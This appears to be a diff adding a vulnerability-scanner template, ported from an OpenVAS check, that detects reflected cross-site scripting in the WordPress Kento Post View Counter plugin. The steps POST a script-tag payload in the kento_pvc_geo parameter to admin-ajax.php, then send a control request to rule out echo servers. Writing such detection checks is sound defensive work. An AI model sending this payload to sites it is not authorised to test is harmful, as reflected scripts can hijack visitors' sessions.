@@ -1,0 +1,99 @@
+# WordPress Kento Post View Counter plugin — reflected cross-site scripting in the kento_pvc_geo parameter
+#
+# The kento_pvc_top_geo ajax action of the Kento Post View Counter plugin prints the kento_pvc_geo parameter of a
+# POST request into its reply without escaping it, so a script tag in it runs in the visitor's browser.
+#
+# Detection (QoD 70, read-only): under the web root and the usual WordPress directories, POST
+# <dir>/wp-admin/admin-ajax.php with action=kento_pvc_top_geo&kento_pvc_geo=<script>alert('noctis<random>')</script>
+# must answer 200 with the script tag unescaped, as the source checks. The same body sent with another action
+# name must not return the tag (a server that echoes any POST body is not reported).
+#
+# Ported from OpenVAS/Greenbone NVT 2016/sw_wordpress_kento_post_viewer_counter_plugin_mult_vuln.nasl
+# (GPL-2.0-only), its XSS part.
+# Improvement over the NASL: the payload carries a random marker and a control request rules out echo servers.
+uid: 91087a17-51b3-451c-bae3-7ef29623f4eb
+name: "WordPress Kento Post View Counter plugin kento_pvc_geo reflected cross-site scripting"
+description: |
+  The kento_pvc_top_geo ajax action of the WordPress Kento Post View Counter plugin reflects its
+  kento_pvc_geo parameter into the reply without escaping it, which allows cross-site scripting.
+
+  This check posts to wp-admin/admin-ajax.php under the web root and the common WordPress directories with a
+  kento_pvc_geo value that is a script tag carrying a random marker. The issue is reported when the reply is
+  HTTP 200 and returns the script tag unescaped, while the same body sent with a different action name does not
+  return it. Nothing is written to the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [wordpress, wp-plugin, kento-post-view-counter, xss]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2016/sw_wordpress_kento_post_viewer_counter_plugin_mult_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      #{ tag: "<script>alert('" + m + "')</script>", body: "kento_pvc_geo=<script>alert('" + m + "')</script>", ctl: "noctis" + rand_hex(6) }
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: base
+      over: ["", "/wordpress", "/wp", "/blog"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: inject
+    action: http_request
+    method: POST
+    path: "{{base}}/wp-admin/admin-ajax.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "action=kento_pvc_top_geo&{{sc.body}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: resp
+
+  - id: control
+    action: http_request
+    method: POST
+    path: "{{base}}/wp-admin/admin-ajax.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "action={{sc.ctl}}&{{sc.body}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "resp.status == 200 && type_of(resp.body) == \"string\" && stridx(resp.body, sc.tag) >= 0"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: resp.status == 200 && type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0 && type_of(ctl.body) == "string" && ctl.status > 0 && stridx(ctl.body, sc.tag) < 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress Kento Post View Counter plugin kento_pvc_geo reflected cross-site scripting"
+        description: "A POST to wp-admin/admin-ajax.php with the kento_pvc_top_geo action and a script tag in the kento_pvc_geo parameter returned the tag unescaped, while the same body sent with a different action did not: the parameter is reflected and the reply is open to cross-site scripting."
+        remediation: "Update or remove the Kento Post View Counter plugin."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "POST {{base}}/wp-admin/admin-ajax.php action=kento_pvc_top_geo reflected the script tag of kento_pvc_geo unescaped"
+      stop: true
